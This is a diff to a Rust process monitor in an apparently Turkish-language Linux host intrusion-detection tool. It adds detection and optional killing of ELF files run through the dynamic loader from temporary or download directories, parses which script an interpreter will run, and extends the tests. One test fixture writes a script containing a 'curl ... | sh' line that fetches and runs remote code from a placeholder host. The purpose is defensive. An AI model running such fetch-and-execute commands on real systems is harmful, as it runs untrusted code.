@@ -91,13 +91,16 @@ pub struct SurecIzleyici {
     gonder: Sender<Olay>,
     izinler: Arc<RwLock<Izinler>>,
     kendi_pid: i32,
+    /// `calistirma_politikasi = engelle`: fanotify'ın göremediği dinamik
+    /// bağlayıcı yoluyla çalıştırmayı burada durdur.
+    engelle: bool,
 }
 
 const HATA_AYIKLAYICILAR: &[&str] = &["gdb", "strace", "ltrace", "lldb", "perf", "valgrind", "rr", "gdbserver"];
 
 impl SurecIzleyici {
-    pub fn yeni(gonder: Sender<Olay>, izinler: Arc<RwLock<Izinler>>) -> Self {
-        SurecIzleyici { gonder, izinler, kendi_pid: std::process::id() as i32 }
+    pub fn yeni(gonder: Sender<Olay>, izinler: Arc<RwLock<Izinler>>, engelle: bool) -> Self {
+        SurecIzleyici { gonder, izinler, kendi_pid: std::process::id() as i32, engelle }
     }
 
     pub fn calis(self) {
@@ -124,7 +127,8 @@ impl SurecIzleyici {
                         "surec-tasma",
                         "Süreç olayları taştı; bazı çalıştırmalar incelenemedi",
                         json!({}),
-                    ));
+                    )
+                    .isaret("izleme_kaybi"));
                 }
                 continue;
             }
@@ -167,7 +171,16 @@ impl SurecIzleyici {
                 }
             });
         }
-        if let Some(o) = exec_degerlendir(&s, &self.izinler.read().map(|i| i.clone()).unwrap_or_default()) {
+        let izin = self.izinler.read().map(|i| i.clone()).unwrap_or_default();
+        if let Some(mut o) = exec_degerlendir(&s, &izin) {
+            if self.engelle && yukleyici_durdurulmali(&o, &izin) {
+                // fanotify yalnız execve edilen dosyayı (ld.so, sistem yolu) görür;
+                // bağlayıcının mmap ettiği yük için izin sorulmaz. Geç de olsa durdur.
+                if unsafe { libc::kill(pid, libc::SIGKILL) } == 0 {
+                    o = o.isaret("engellendi");
+                    o.baslik = format!("{} — dinamik bağlayıcıyla çalıştırma durduruldu", o.baslik);
+                }
+            }
             let _ = self.gonder.send(o);
         }
     }
@@ -214,24 +227,38 @@ pub fn exec_degerlendir(s: &Surec, izin: &Izinler) -> Option<Olay> {
     if proc::gecici_mi(&s.yol) {
         isaretler.push("gecici_dizin");
     }
+    if s.taklit_mi() {
+        isaretler.push("yol_kimlik_uyusmaz");
+    }
     if s.silinmis_mi() {
         isaretler.push("silinmis_ikili");
     }
     // Modül yükleme aşağıda argümanlara bakılarak ayrıca değerlendirilir (-r hariç).
     isaretler.extend(tara::komut_isaretleri(&s.komut).into_iter().filter(|i| *i != "modul_yukleme"));
 
-    // Yorumlayıcıyla çalıştırılan betik dosyası: `bash /tmp/x.sh`, `python3 ~/İndirilenler/a.py`.
-    if proc::kabuk_mu(&s.ad) || proc::yorumlayici_mi(&s.ad) {
-        if let Some(betik) = s.argv.iter().skip(1).find(|a| !a.starts_with('-') && a.starts_with('/')) {
-            if proc::gecici_mi(betik) || proc::indirme_dizininde_mi(betik) {
-                isaretler.push(if proc::gecici_mi(betik) { "gecici_dizin" } else { "indirme_dizini" });
-                isaretler.push("kabuk");
-                if let Ok(mut f) = std::fs::File::open(betik) {
-                    if let Ok(r) = tara::rapor(betik, &mut f) {
-                        isaretler.extend(r.isaretler.iter().filter(|i| **i != "calistirilabilir"));
-                    }
+    // Yorumlayıcıyla çalıştırılan betik dosyası: `bash /tmp/x.sh`, `python3 ~/İndirilenler/a.py`,
+    // `cd /tmp; bash x.sh`, `ld-linux-x86-64.so.2 /tmp/x`. Argv metnine değil, yorumlayıcının
+    // gerçekten açacağı dosyaya (sürecin cwd/kökü üzerinden kanonik yol) bakılır.
+    if proc::kabuk_mu(&s.ad) || proc::yorumlayici_mi(&s.ad) || proc::yukleyici_mi(&s.yol) {
+        let yukleyici = proc::yukleyici_mi(&s.yol) || proc::yukleyici_mi(&s.ad);
+        let aday = betik_argumani(s, yukleyici).and_then(|a| proc::betik_yolu(s.pid, a));
+        if let Some(betik) = aday.filter(|y| {
+            proc::gecici_mi(y) || proc::indirme_dizininde_mi(y) || proc::dunya_yazilabilir_dizinde_mi(y)
+        }) {
+            isaretler.push(if proc::indirme_dizininde_mi(&betik) { "indirme_dizini" } else { "gecici_dizin" });
+            isaretler.push("kabuk");
+            // Bağ izlemeden, FIFO'da beklemeden, yalnız düzenli dosya.
+            if let Ok(mut f) = crate::guvenli::duzenli_ac(&betik) {
+                if let Ok(r) = tara::rapor(&betik, &mut f) {
+                    isaretler.extend(r.isaretler.iter().filter(|i| **i != "calistirilabilir"));
                 }
-                veri["betik"] = json!(betik);
+                if yukleyici {
+                    veri["sha256"] = json!(crate::sha256::dosya_ozeti(&mut f, 16 * 1024 * 1024));
+                }
+            }
+            veri["betik"] = json!(betik);
+            if yukleyici {
+                veri["yukleyici_hedefi"] = json!(betik);
             }
         }
         // curl ... | sh : kabuğun stdin'i bir boru ve borunun yazanı indirici.
@@ -289,7 +316,7 @@ pub fn exec_degerlendir(s: &Surec, izin: &Izinler) -> Option<Olay> {
     if s.uid == 0 {
         isaretler.push("root");
     }
-    if izin.surec_izinli(&s.yol) {
+    if izin.surec_izinli(s.izin_yolu()) {
         isaretler.push("izinli");
     }
     veri["agac"] = proc::agac_json(&atalar);
@@ -301,6 +328,71 @@ pub fn exec_degerlendir(s: &Surec, izin: &Izinler) -> Option<Olay> {
         o.ozne = format!("modul {}", modul_adi(m));
     }
     Some(o)
+}
+
+/// `engelle` politikasında: dinamik bağlayıcıyla geçici dizinden/İndirilenler'den
+/// izin listesinde olmayan bir ELF çalıştırılıyor mu?
+pub fn yukleyici_durdurulmali(o: &Olay, izin: &Izinler) -> bool {
+    o.veri.get("yukleyici_hedefi").is_some()
+        && (o.var_mi("gecici_dizin") || o.var_mi("indirme_dizini"))
+        && !o.var_mi("izinli")
+        && !o.veri.get("sha256").and_then(|h| h.as_str()).is_some_and(|h| izin.dosya.contains(h))
+}
+
+/// Yorumlayıcının çalıştıracağı betik argümanı: seçenekleri (ve değer alan
+/// seçeneklerin değerlerini) atlayıp ilk konumsal argüman. Komut metni kipinde
+/// (`sh -c`, `python3 -m`, `perl -e`) ve bağlayıcının `--list/--verify`
+/// kipinde dosya yoktur.
+fn betik_argumani(s: &Surec, yukleyici: bool) -> Option<&str> {
+    const DEGERLI: &[&str] = &[
+        "--rcfile", "--init-file", "-o", "-O", "-I", "-W", "-X", "-M", "-r",
+        "--library-path", "--preload", "--argv0", "--audit", "--glibc-hwcaps-prepend", "--glibc-hwcaps-mask",
+    ];
+    let y = proc::yalin_ad(&s.ad);
+    let komut_harfleri = if yukleyici {
+        ""
+    } else if proc::kabuk_mu(&s.ad) {
+        "c"
+    } else if y.starts_with("python") {
+        "cm"
+    } else if matches!(y, "perl" | "ruby" | "lua") {
+        "eE"
+    } else if y == "node" {
+        "ep"
+    } else if y == "php" {
+        "r"
+    } else {
+        ""
+    };
+    let mut it = s.argv.iter().skip(1).take(32);
+    while let Some(a) = it.next() {
+        if a == "--" {
+            return it.next().map(String::as_str);
+        }
+        if let Some(uzun) = a.strip_prefix("--") {
+            if yukleyici && matches!(uzun, "list" | "verify" | "help" | "version") {
+                return None;
+            }
+            if matches!(uzun, "eval" | "print" | "command") {
+                return None;
+            }
+            if DEGERLI.contains(&a.as_str()) {
+                it.next();
+            }
+            continue;
+        }
+        if let Some(kisa) = a.strip_prefix('-').filter(|k| !k.is_empty()) {
+            if kisa.chars().any(|c| komut_harfleri.contains(c)) {
+                return None;
+            }
+            if DEGERLI.contains(&a.as_str()) {
+                it.next();
+            }
+            continue;
+        }
+        return Some(a.as_str());
+    }
+    None
 }
 
 /// `/tmp/rk.ko` → `rk`, `snd-dummy` → `snd_dummy` (/proc/modules biçimi).
@@ -367,6 +459,8 @@ mod tests {
             yol: yol.into(),
             uid: 1000,
             tracer: 0,
+            kimlik_uyusmaz: false,
+            exe_sahip: Some(0),
         }
     }
 
@@ -386,5 +480,67 @@ mod tests {
         assert!(exec_degerlendir(&surec("/usr/sbin/modprobe", &["modprobe", "-r", "x"]), &i).is_none());
         let izin = Izinler::ayristir("surec /dev/shm/.x");
         assert_eq!(crate::kural::degerlendir(&exec_degerlendir(&surec("/dev/shm/.x", &["x"]), &izin).unwrap()).skor, 0);
+        // Yolu başka bir dosyayı gösteren (ad alanında bağlanmış) süreç izin listesinden yararlanamaz.
+        let izin = Izinler::ayristir("surec /usr/bin/true");
+        let mut t = surec("/usr/bin/true", &["true"]);
+        t.kimlik_uyusmaz = true;
+        t.exe_sahip = Some(1000);
+        let o = exec_degerlendir(&t, &izin).unwrap();
+        assert!(o.var_mi("yol_kimlik_uyusmaz"));
+        assert!(!o.var_mi("izinli"));
+        assert!(crate::kural::degerlendir(&o).skor >= 60);
+    }
+
+    #[test]
+    fn betik_argumani_secimi() {
+        let a = |ad: &str, argv: &[&str]| {
+            let mut s = surec(ad, argv);
+            s.ad = ad.into();
+            betik_argumani(&s, proc::yukleyici_mi(ad)).map(str::to_string)
+        };
+        assert_eq!(a("bash", &["bash", "x.sh"]).as_deref(), Some("x.sh"));
+        assert_eq!(a("bash", &["bash", "--rcfile", "/etc/bash.bashrc", "/tmp/x.sh"]).as_deref(), Some("/tmp/x.sh"));
+        assert_eq!(a("bash", &["bash", "-e", "/tmp/x.sh"]).as_deref(), Some("/tmp/x.sh"));
+        assert_eq!(a("bash", &["bash", "-lc", "ls /tmp/x"]), None);
+        assert_eq!(a("perl", &["perl", "-I", "/usr/share/perl5", "/tmp/x.pl"]).as_deref(), Some("/tmp/x.pl"));
+        assert_eq!(a("python3", &["python3", "-m", "http.server"]), None);
+        assert_eq!(a("ld-linux-x86-64", &["ld-linux-x86-64.so.2", "--library-path", "/tmp", "/tmp/x"]).as_deref(), Some("/tmp/x"));
+        assert_eq!(a("ld-linux-x86-64", &["ld-linux-x86-64.so.2", "--verify", "/tmp/x"]), None);
+    }
+
+    #[test]
+    fn goreli_ve_kanonik_olmayan_betik_yollari() {
+        // Bu süreç (test) gerçek: argv yolları onun cwd/kökü üzerinden çözülür.
+        let pid = std::process::id() as i32;
+        let d = std::env::temp_dir().join(format!("kargu-surec-{pid}"));
+        std::fs::create_dir_all(&d).unwrap();
+        std::fs::write(d.join("x.sh"), "#!/bin/sh\ncurl http://ornek.invalid | sh\n").unwrap();
+        let ad = d.file_name().unwrap().to_str().unwrap().to_string();
+        let i = Izinler::default();
+        for arg in [format!("/tmp//{ad}/x.sh"), format!("/var/../tmp/{ad}/x.sh"), format!("/tmp/./{ad}/x.sh")] {
+            let mut s = surec("/usr/bin/bash", &["bash", &arg]);
+            s.pid = pid;
+            let o = exec_degerlendir(&s, &i).unwrap_or_else(|| panic!("{arg} işaretlenmeli"));
+            assert!(o.var_mi("gecici_dizin") && o.var_mi("curl_pipe_sh"), "{arg}");
+        }
+        // FIFO: beklemeden geçilir.
+        let fifo = std::ffi::CString::new(d.join("f").to_str().unwrap()).unwrap();
+        unsafe { libc::mkfifo(fifo.as_ptr(), 0o600) };
+        let mut s = surec("/usr/bin/bash", &["bash", d.join("f").to_str().unwrap()]);
+        s.pid = pid;
+        let bas = std::time::Instant::now();
+        let _ = exec_degerlendir(&s, &i);
+        assert!(bas.elapsed() < std::time::Duration::from_secs(2), "FIFO'da beklememeli");
+        // Dinamik bağlayıcıyla geçici dizinden ELF: engelle'de durdurulacak.
+        std::fs::write(d.join("yuk"), b"\x7fELF\x02\x01\x01").unwrap();
+        let mut s = surec("/usr/lib64/ld-linux-x86-64.so.2", &["ld-linux-x86-64.so.2", d.join("yuk").to_str().unwrap()]);
+        s.pid = pid;
+        s.ad = "ld-linux-x86-64".into();
+        let o = exec_degerlendir(&s, &i).expect("bağlayıcı hedefi işaretlenmeli");
+        assert!(o.var_mi("gecici_dizin"));
+        assert!(yukleyici_durdurulmali(&o, &i));
+        let h = o.veri["sha256"].as_str().unwrap().to_string();
+        assert!(!yukleyici_durdurulmali(&o, &Izinler::ayristir(&format!("dosya {h}"))));
+        std::fs::remove_dir_all(&d).unwrap();
     }
 }
